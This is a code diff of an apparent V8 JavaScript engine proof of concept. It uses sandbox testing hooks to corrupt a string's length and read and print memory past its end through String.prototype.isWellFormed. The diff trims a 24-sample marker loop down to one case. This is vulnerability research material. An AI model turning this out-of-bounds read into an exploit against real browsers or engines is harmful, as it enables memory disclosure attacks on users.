@@ -6,32 +6,18 @@ if (typeof Sandbox !== 'object' || typeof Sandbox.corruptObjectField !== 'functi
 }
 const EXACT = 4096;
 const OVER = 128;
-const PAIRS = 24;
-const paths = [];
-for (let i = 0; i < PAIRS; ++i) {
-  const id = String(i).padStart(3, '0');
-  const aPath = 'pocs/ext-layout-a-' + id + '.txt';
-  const bPath = 'pocs/ext-layout-b-' + id + '.txt';
-  const a = read(aPath);
-  const b = read(bPath);
-  const holder = '\u0800' + a;
-  paths.push({id, a, b, holder});
+const a = read('pocs/ext-pad-a.txt');
+const b = read('pocs/ext-pad-b.txt');
+const holder = '\u0800' + a;
+print('A.length=' + a.length + ' B.length=' + b.length +
+      ' A.tagged=' + Sandbox.getAddressOf(a) +
+      ' B.tagged=' + Sandbox.getAddressOf(b));
+%DebugPrint(a);
+Sandbox.corruptObjectField(holder, 'length', 1 + EXACT + OVER);
+String.prototype.isWellFormed.call(holder);
+let got = '';
+for (let k = EXACT; k < EXACT + 12; ++k) {
+  got += String.fromCharCode(holder.charCodeAt(k) & 0xff);
 }
-print('PAIRS=' + paths.length + ' length=' + EXACT + ' over=' + OVER);
-let matches = 0;
-for (const p of paths) {
-  Sandbox.corruptObjectField(p.holder, 'length', 1 + EXACT + OVER);
-  String.prototype.isWellFormed.call(p.holder);
-  let got = '';
-  for (let k = EXACT; k < EXACT + 12; ++k) {
-    got += String.fromCharCode(p.holder.charCodeAt(k) & 0xff);
-  }
-  const marker = 'MARKER_' + p.id + '_';
-  if (got === marker.slice(0, 12)) {
-    ++matches;
-    print('MATCH id=' + p.id + ' marker=' + JSON.stringify(got));
-  }
-  // Avoid retaining the corrupted ConsString after this sample.
-}
-print('SUMMARY pairs=' + PAIRS + ' matches=' + matches +
-      ' bytes_read_per_pair=12 payloads=generated_markers_only');
+print('LEAK_HEAD=' + JSON.stringify(got));
+print('MARKER_MATCH=' + (got.indexOf('MARKER_B_') === 0));
